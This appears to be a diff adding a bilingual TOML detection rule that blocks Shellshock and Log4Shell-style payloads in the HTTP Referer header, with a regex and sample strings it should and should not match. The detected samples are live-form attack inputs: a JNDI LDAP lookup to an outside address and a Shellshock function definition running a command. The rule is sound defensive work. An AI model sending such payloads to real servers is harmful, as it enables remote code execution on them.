@@ -1,0 +1,15 @@
+id = "AT-0008"
+title = "Attack hidden in the referring page"
+title_es = "Ataque escondido en la página de origen"
+family = "attack-command"
+action = "block"
+field = "referer"
+pattern = '''\(\)\s*\{\s*:?\s*;\s*\}\s*;|\$\{(jndi|\$\{|env:|lower:)'''
+detects = [
+  '''${jndi:ldap://203.0.113.5/a}''',
+  '''() { :; }; /bin/ping 203.0.113.5''',
+]
+ignores = [
+  '''https://www.example.org/search?q=jndi+ldap''',
+  '''https://www.example.org/a(b){c}''',
+]
